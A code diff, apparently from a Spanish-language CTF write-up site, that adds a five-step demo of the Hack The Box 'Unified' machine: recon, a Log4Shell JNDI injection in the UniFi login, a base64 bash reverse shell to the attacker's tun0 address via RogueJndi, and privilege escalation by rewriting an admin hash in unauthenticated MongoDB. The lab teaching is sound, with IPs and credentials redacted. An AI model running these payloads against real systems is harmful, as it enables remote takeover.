@@ -1,4 +1,4 @@
-// Demos vivas de los writeups: la cadena de ataque contada en 4 pasos.
+// Demos vivas de los writeups: la cadena de ataque contada en 4-5 pasos.
 // Conceptuales: sin IPs ($TARGET), sin flags y con las credenciales tapadas (███).
 // Incluyen los fallos reales de la sección "Mistakes and difficulties" de cada writeup.
 // Si la máquina más reciente no tiene demo aquí, se genera una automática con sus técnicas.
@@ -6,6 +6,36 @@ export type Line = ["p" | "m" | "o" | "f", string]; // p=comando · m=salida · 
 export interface Step { n: string; name: string; hint: string; lines: Line[] }
 
 export const demos: Record<string, Step[]> = {
+  unified: [
+    { n: "01", name: "Recon", hint: "Nmap se equivoca; el certificado no", lines: [
+      ["p", "nmap -sT -Pn -sCV $TARGET"], ["m", "22/tcp    ssh    OpenSSH 8.2p1"], ["m", "8080/tcp  http   Apache Tomcat → redirige a 8443"],
+      ["m", "8443/tcp  ssl/nagios-nsca"], ["f", "✗ nmap adivina mal el servicio del 8443"],
+      ["o", "✓ el título y el certificado TLS dicen UniFi Network"], ["o", "✓ versión 6.4.54 en el login → vulnerable a Log4Shell (CVE-2021-44228)"]] },
+    { n: "02", name: "Log4Shell", hint: "Un texto en el login que el servidor ejecuta", lines: [
+      ["m", "# Log4j no solo guarda el texto del log: interpreta ${jndi:…} y va a buscar un objeto remoto"],
+      ["m", "Burp › POST /api/login › el campo \"remember\" acaba en el log"], ["p", "\"remember\": \"${jndi:ldap://$TUN0/test}\""],
+      ["p", "sudo tcpdump -i tun0 port 389"], ["o", "✓ el objetivo llama a mi puerto LDAP → es vulnerable"],
+      ["m", "# rogue-jndi: un LDAP falso que responde con un objeto Java que ejecuta mi comando"],
+      ["p", "\"remember\": \"${jndi:ldap://$TUN0:1389/o=tomcat}\""]] },
+    { n: "03", name: "Shell", hint: "Reverse shell en base64 y terminal de verdad", lines: [
+      ["m", "# reverse shell: es la víctima la que se conecta a mí, así que el firewall no la frena"],
+      ["p", "echo 'bash -c bash -i >&/dev/tcp/$TUN0/4444 0>&1' | base64"],
+      ["m", "# en base64 para que > & y los espacios no se rompan al pasar por Java"],
+      ["p", "java -jar RogueJndi-1.1.jar --command \"bash -c {echo,███}|{base64,-d}|{bash,-i}\" --hostname $TUN0"],
+      ["p", "nc -lvnp 4444"], ["o", "✓ Connection received → whoami: unifi"],
+      ["f", "✗ shell en bruto: sin prompt, y un Ctrl+C la mata"],
+      ["p", "script /dev/null -c bash"], ["m", "# script abre una pseudo-terminal (pty): prompt y comandos interactivos"],
+      ["o", "✓ unifi@unified:/usr/lib/unifi$"]] },
+    { n: "04", name: "Escalada", hint: "MongoDB local sin contraseña", lines: [
+      ["p", "ps aux | grep mongo"], ["m", "mongod --port 27117 --bind_ip 127.0.0.1"],
+      ["m", "# solo escucha en local… pero yo ya estoy dentro"],
+      ["p", "mongo --port 27117 ace --eval \"db.admin.find().forEach(printjson);\""], ["m", "\"name\": \"administrator\", \"x_shadow\": \"$6$███\""],
+      ["o", "✓ sin autenticación: puedo leer y escribir"], ["m", "# no hace falta crackear el hash: lo cambio por uno mío"],
+      ["p", "mkpasswd -m sha-512 ███"], ["p", "db.admin.update({…}, {$set: {\"x_shadow\": \"$6$███\"}})"], ["o", "✓ nModified: 1"]] },
+    { n: "05", name: "Root", hint: "La contraseña de root, guardada en el panel", lines: [
+      ["m", "login en UniFi como administrator con mi contraseña"], ["m", "Settings › Site › Device Authentication"],
+      ["m", "SSH username: root · password: ███"], ["p", "ssh root@$TARGET"], ["o", "✓ root@unified:~#"]] },
+  ],
   oopsie: [
     { n: "01", name: "Recon", hint: "Dos puertos y un login escondido", lines: [
       ["p", "htb-scaffolder --name Oopsie --ip $TARGET"], ["m", "22/tcp  ssh   OpenSSH 7.6p1"], ["m", "80/tcp  http  Apache 2.4.29"],
